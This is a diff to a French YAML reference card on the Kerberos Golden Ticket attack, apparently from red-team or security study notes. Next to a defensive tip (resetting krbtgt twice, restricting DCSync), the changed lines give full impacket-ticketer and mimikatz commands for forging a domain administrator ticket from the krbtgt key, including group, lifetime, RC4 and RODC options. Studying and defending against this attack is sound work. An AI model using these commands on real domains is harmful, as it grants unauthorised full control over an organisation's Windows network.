@@ -74,5 +74,5 @@ sections:
       - "**Parade** : réinitialiser `krbtgt` **deux fois** à chaque compromission (mot de passe actuel puis historique), et limiter l'accès à DCSync (droit `Replicating Directory Changes`)."
   - titre: Outils
     points:
-      - "`impacket-ticketer -domain domaine.lab -nthash <hash_krbtgt> -domain-sid S-1-5-21-… administrateur` puis `export KRB5CCNAME=administrateur.ccache`."
-      - "Côté Windows : `mimikatz \"kerberos::golden /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /krbtgt:<hash> /id:500 /ptt\"`."
+      - "`impacket-ticketer -domain domaine.lab -domain-sid S-1-5-21-… -aesKey <clé_krbtgt> administrateur` puis `export KRB5CCNAME=administrateur.ccache` — `-nthash <hash_krbtgt>` pour du RC4 (refusé par les DC récents), `-groups 512,513,519` et `-user-id 500` par défaut, `-duration` en jours."
+      - "Côté Windows : mimikatz `kerberos::golden /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /aes256:<clé_krbtgt> /id:500 /groups:513,512,520,518,519 /startoffset:-10 /endin:600 /renewmax:10080 /ptt` — `/krbtgt:<hash>` ou `/rc4:` pour du RC4 ; `/rodc:<numéro>` avec la clé numérotée d'un RODC (fiche RODC)."
